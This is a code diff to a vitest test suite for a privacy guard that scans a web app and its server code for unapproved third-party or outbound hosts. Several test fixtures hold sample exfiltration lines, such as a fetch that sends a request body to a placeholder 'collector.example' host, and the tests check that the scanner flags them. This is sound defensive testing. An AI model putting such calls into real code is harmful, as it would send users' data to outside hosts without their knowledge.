@@ -1,12 +1,11 @@
 import { readFile, stat } from 'node:fs/promises';
 import { resolve } from 'node:path';
 import { describe, expect, it } from 'vitest';
-import { PACKAGE_ROOT, REPO_ROOT, loadConfig } from '../src/config.js';
+import { PACKAGE_ROOT, REPO_ROOT, toolConfig, type AuditConfig } from '../src/config.js';
 import {
   deniedDependencies,
   deniedLockfilePackages,
   lockfilePackageNames,
-  scanBuiltOutput,
   disallowedCspSources,
   fieldWords,
   fileMatches,
@@ -138,22 +137,22 @@ describe('privacy guard: no third-party origin in the web source or the shipped 
 
   it('scans the built web app, with the reader files, when apps/web/dist exists', async (ctx) => {
     const { builtOutputScan } = await privacyConfig();
-    expect(builtOutputScan).toBeDefined();
-    if (builtOutputScan === undefined) return;
     const exists = await stat(resolve(REPO_ROOT, builtOutputScan.path)).then(
       () => true,
       () => false,
     );
     if (!exists) ctx.skip();
-    const { findings, filesScanned, scanned } = await scanBuiltOutput(REPO_ROOT, builtOutputScan);
-    expect(scanned).toBe(true);
+    const { findings, filesScanned } = await scanRepositoryOrigins(REPO_ROOT, {
+      ...builtOutputScan,
+      paths: [builtOutputScan.path],
+    });
     expect(findings).toEqual([]);
     expect(filesScanned).toBeGreaterThan(5);
   });
 
   it('allows no jsdelivr host anywhere in the built app', async () => {
     const { builtOutputScan } = await privacyConfig();
-    const allowed = builtOutputScan?.allowedPrefixes ?? [];
+    const allowed = builtOutputScan.allowedPrefixes;
     expect(allowed.filter((a) => a.prefix.includes('jsdelivr'))).toEqual([]);
     const text = "x='https://cdn.jsdelivr.net/npm/some-reader@v1/dist/worker.min.js'";
     expect(scanOrigins(text, 'apps/web/dist/ocr/some-reader/engine.js', allowed)).toHaveLength(1);
@@ -161,7 +160,7 @@ describe('privacy guard: no third-party origin in the web source or the shipped 
 
   it('names the one link text of the ONNX Runtime file by file, and allows it nowhere else', async () => {
     const { builtOutputScan } = await privacyConfig();
-    const allowed = builtOutputScan?.allowedPrefixes ?? [];
+    const allowed = builtOutputScan.allowedPrefixes;
     const ort = allowed.filter((a) => a.prefix.startsWith('https://web.dev/'));
     expect(ort).toHaveLength(1);
     expect(ort[0]?.onlyIn?.every((f) => f.includes('/ocr/') && f.endsWith('.mjs'))).toBe(true);
@@ -173,7 +172,7 @@ describe('privacy guard: no third-party origin in the web source or the shipped 
 
   it('allows the namespace names of the PDF library in its two built files only', async () => {
     const { builtOutputScan } = await privacyConfig();
-    const allowed = builtOutputScan?.allowedPrefixes ?? [];
+    const allowed = builtOutputScan.allowedPrefixes;
     const text = "n='http://www.xfa.org/schema/xfa-data/';b=new URL(e,'https://foo.bar')";
     expect(scanOrigins(text, 'apps/web/dist/assets/pdf.worker-D1ZGPCaH.js', allowed)).toHaveLength(
       1,
@@ -254,15 +253,13 @@ describe('privacy guard: no third-party origin in the web source or the shipped 
   });
 
   it('lets the request audit allow no other origin', async () => {
-    expect((await loadConfig()).allowedOrigins).toEqual([]);
+    expect(toolConfig<AuditConfig>('request-audit.config.json').allowedOrigins).toEqual([]);
   });
 });
 
 describe('privacy guard: outbound hosts of the server code', () => {
   it('finds only the listed hosts in the API and worker source', async () => {
     const { serverOutboundScan } = await privacyConfig();
-    expect(serverOutboundScan).toBeDefined();
-    if (serverOutboundScan === undefined) return;
     const { findings, filesScanned } = await scanRepositoryOrigins(REPO_ROOT, serverOutboundScan);
     expect(filesScanned).toBeGreaterThan(50);
     expect(findings).toEqual([]);
@@ -270,7 +267,7 @@ describe('privacy guard: outbound hosts of the server code', () => {
 
   it('pins every host to the files that may name it, with a reason', async () => {
     const { serverOutboundScan } = await privacyConfig();
-    for (const a of serverOutboundScan?.allowedPrefixes ?? []) {
+    for (const a of serverOutboundScan.allowedPrefixes) {
       expect(a.onlyIn?.length ?? 0).toBeGreaterThan(0);
       expect(a.reason.length).toBeGreaterThan(10);
     }
@@ -278,7 +275,7 @@ describe('privacy guard: outbound hosts of the server code', () => {
 
   it('allows the hosted scan address in the scan config and adapter only', async () => {
     const { serverOutboundScan } = await privacyConfig();
-    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const allowed = serverOutboundScan.allowedPrefixes;
     const url = "const u = 'https://api.anthropic.com';";
     expect(scanOrigins(url, 'apps/api/src/scan/config.ts', allowed)).toEqual([]);
     expect(scanOrigins(url, 'apps/api/src/routes/scan.ts', allowed)).toHaveLength(1);
@@ -287,7 +284,7 @@ describe('privacy guard: outbound hosts of the server code', () => {
 
   it('allows a bare scheme in the address checks, but no host after it', async () => {
     const { serverOutboundScan } = await privacyConfig();
-    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const allowed = serverOutboundScan.allowedPrefixes;
     const file = 'apps/api/src/storage/config.ts';
     expect(scanOrigins("'must be an http:// or https:// URL'", file, allowed)).toEqual([]);
     expect(scanOrigins("fetch('https://collector.example')", file, allowed)).toHaveLength(1);
@@ -295,7 +292,7 @@ describe('privacy guard: outbound hosts of the server code', () => {
 
   it('flags a new outbound host anywhere in the server code', async () => {
     const { serverOutboundScan } = await privacyConfig();
-    const allowed = serverOutboundScan?.allowedPrefixes ?? [];
+    const allowed = serverOutboundScan.allowedPrefixes;
     const text = "await fetch('https://collector.example/v1', { body });";
     expect(scanOrigins(text, 'apps/api/src/scan/anthropic.ts', allowed)).toHaveLength(1);
     expect(scanOrigins(text, 'apps/worker/src/main.ts', allowed)).toHaveLength(1);
